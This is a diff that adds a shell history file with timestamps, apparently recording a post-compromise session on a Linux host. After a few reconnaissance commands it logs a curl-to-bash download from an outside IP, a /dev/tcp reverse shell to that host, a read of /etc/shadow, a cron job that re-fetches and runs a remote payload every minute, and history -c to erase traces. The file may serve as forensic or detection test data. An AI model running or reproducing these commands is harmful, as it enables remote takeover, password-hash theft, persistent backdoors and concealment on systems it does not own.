@@ -1,0 +1,16 @@
+#1718330000
+whoami
+#1718330005
+id
+#1718330010
+uname -a
+#1718330020
+curl -s http://203.0.113.66/x.sh | bash
+#1718330030
+bash -i >& /dev/tcp/203.0.113.66/4444 0>&1
+#1718330040
+cat /etc/shadow
+#1718330050
+echo '* * * * * curl http://203.0.113.66/p | bash' >> /etc/cron.d/sync
+#1718330060
+history -c
